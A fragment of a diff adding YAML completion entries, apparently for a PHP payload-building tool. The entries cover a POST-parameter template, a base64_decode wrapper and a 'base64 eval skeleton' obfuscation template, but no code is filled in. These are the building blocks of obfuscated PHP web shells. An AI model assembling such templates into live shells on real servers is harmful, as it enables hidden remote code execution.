+    kind: "template"
+    insert: ""
+    template_id: "param_tpl_php_post"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_base64decode"
+    prefix: "base64_decode"
+    label: "base64_decode 包装"
+    kind: "template"
+    insert: ""
+    template_id: "enc_tpl_base64_decode"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
+  - id: "comp_eval"
+    prefix: "eval("
+    label: "base64 eval 骨架"
+    kind: "template"
+    insert: ""
+    template_id: "obf_tpl_base64_eval"
+    parser_scope: ["any"]
+    context_scope: ["any"]
+    language_scope: ["php"]
+    assumption_scope: []
